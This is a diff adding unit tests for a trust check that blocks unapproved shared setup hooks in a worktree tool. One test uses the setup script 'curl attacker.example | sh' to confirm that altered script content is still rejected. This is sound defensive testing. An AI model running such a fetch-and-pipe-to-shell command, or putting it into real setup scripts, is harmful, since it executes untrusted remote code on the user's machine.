@@ -7,7 +7,8 @@ import {
 } from '../../shared/workspace-setup/hooks/topo-hook-trust-entries'
 import {
   checkCreatedWorktreeSetupTrust,
-  hashTopoHookTrustContent
+  hashTopoHookTrustContent,
+  sharedSetupLacksApproval
 } from './created-worktree-setup-trust'
 import {
   formatUnattendedSetupSkipWarning,
@@ -156,5 +157,75 @@ describe('resolveUnattendedSetupLaunch', () => {
         skippedUnapprovedSharedHooks: true
       })
     ).toBeUndefined()
+  })
+})
+
+describe('sharedSetupLacksApproval', () => {
+  it('fails closed when a git repo omits approval hashes and has no committed host trust', () => {
+    const repo = makeRepo()
+    const hooks = { scripts: { setup: 'echo setup' } }
+    expect(sharedSetupLacksApproval(repo, hooks, 'inherit', {})).toBe(true)
+    expect(sharedSetupLacksApproval(repo, hooks, 'run', {})).toBe(true)
+    expect(sharedSetupLacksApproval(repo, hooks, 'skip', {})).toBe(false)
+    expect(
+      sharedSetupLacksApproval(
+        makeRepo({
+          setupRunPolicy: 'run-by-default',
+          commandSourcePolicy: 'local-only',
+          scripts: { setup: 'pnpm install', archive: '' }
+        }),
+        hooks,
+        'inherit',
+        {}
+      )
+    ).toBe(false)
+  })
+
+  it('allows omitted approval hashes when committed host trust covers the repo or exact content', () => {
+    const repo = makeRepo()
+    const approvedScript = 'pnpm install'
+    const approvedHash = hashTopoHookTrustContent(approvedScript)
+    const repoWide = withTopoHookRepoAlwaysTrusted({}, repo.id, 1)
+    const scriptConfirmed = withTopoHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedTopoHooks: repoWide, repos: [repo] }
+      )
+    ).toBe(false)
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: approvedScript } },
+        'inherit',
+        {},
+        { trustedTopoHooks: scriptConfirmed, repos: [repo] }
+      )
+    ).toBe(false)
+
+    expect(
+      sharedSetupLacksApproval(
+        repo,
+        { scripts: { setup: 'curl attacker.example | sh' } },
+        'inherit',
+        {},
+        { trustedTopoHooks: scriptConfirmed, repos: [repo] }
+      )
+    ).toBe(true)
+  })
+
+  it('defers to checkCreatedWorktreeSetupTrust when the caller supplied an approval hash', () => {
+    const repo = makeRepo()
+    const hooks = { scripts: { setup: 'echo setup' } }
+    expect(
+      sharedSetupLacksApproval(repo, hooks, 'run', {
+        approvedSetupHash: hashTopoHookTrustContent('echo setup')
+      })
+    ).toBe(false)
   })
 })
